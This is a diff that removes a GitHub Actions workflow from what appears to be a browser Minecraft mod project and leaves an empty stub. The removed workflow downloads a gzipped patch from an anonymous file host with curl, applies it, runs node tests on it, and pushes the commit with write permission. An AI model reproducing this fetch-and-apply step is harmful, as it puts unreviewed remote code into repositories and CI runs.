@@ -1,24 +1,3 @@
-name: apply aeronautics drop 4
-on:
-  push:
-    branches: [feat/aeronautics-drop-4]
-permissions:
-  contents: write
-jobs:
-  apply:
-    runs-on: ubuntu-latest
-    steps:
-      - uses: actions/checkout@v4
-      - name: Apply patch
-        run: |
-          set -euo pipefail
-          curl -fsSL https://envs.sh/aI0JWsWN.gz -o /tmp/p.gz
-          gzip -dc /tmp/p.gz > /tmp/p.patch
-          git apply --whitespace=nowarn /tmp/p.patch
-          node --check target_teavm_263/wasm-gc/minecraft-web-jvm-translator.js
-          node --test scripts/mod_engine/aeronautics_assets.test.mjs
-          git config user.name github-actions
-          git config user.email github-actions@github.com
-          git add target_teavm_263/wasm-gc/minecraft-web-jvm-translator.js scripts/mod_engine/aeronautics_assets.test.mjs webcraft-version.json
-          git commit -m "fix: Sable static pipeline accepts physics config updates (aeronautics drop 4)"
-          git push origin HEAD:feat/aeronautics-drop-4
+name: removed
+on: workflow_dispatch
+jobs: {}
